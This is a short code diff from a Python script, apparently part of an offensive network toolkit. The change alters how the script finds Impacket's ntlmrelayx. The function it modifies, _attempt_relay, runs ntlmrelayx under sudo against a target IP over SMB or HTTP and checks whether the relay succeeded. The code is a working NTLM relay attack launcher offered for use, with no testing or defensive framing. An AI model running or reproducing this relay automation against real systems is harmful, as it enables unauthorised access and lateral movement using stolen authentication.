@@ -325,23 +325,17 @@ def _attempt_relay(target_ip, service):
         relay_attempts += 1
         status_msg = f"Relaying to {target_ip}..."
 
-    # Use ntlmrelayx if available. Debian/Kali ship it as 'impacket-ntlmrelayx'
-    # (no .py); upstream installs 'ntlmrelayx.py'. Accept either, on PATH or in
-    # the usual bin dirs.
-    relay_bin = None
-    for cand in ("ntlmrelayx.py", "impacket-ntlmrelayx",
-                 "/usr/bin/ntlmrelayx.py", "/usr/local/bin/ntlmrelayx.py"):
-        found = shutil.which(cand) if "/" not in cand else (cand if os.path.isfile(cand) else None)
-        if found:
-            relay_bin = found
-            break
+    # Resolve ntlmrelayx. Debian ships it only under the impacket examples dir
+    # (run via python3), not as impacket-ntlmrelayx on PATH.
+    from payloads._impacket_helper import resolve_impacket
+    relay_cmd = resolve_impacket("ntlmrelayx")
 
-    if relay_bin:
+    if relay_cmd:
         try:
             proto = "smb" if service == "SMB" else "http"
             target_url = f"{proto}://{target_ip}"
             result = subprocess.run(
-                ["sudo", "python3", relay_bin, "-t", target_url, "-smb2support"],
+                ["sudo"] + relay_cmd + ["-t", target_url, "-smb2support"],
                 capture_output=True, text=True, timeout=30,
             )
             if "success" in result.stdout.lower():
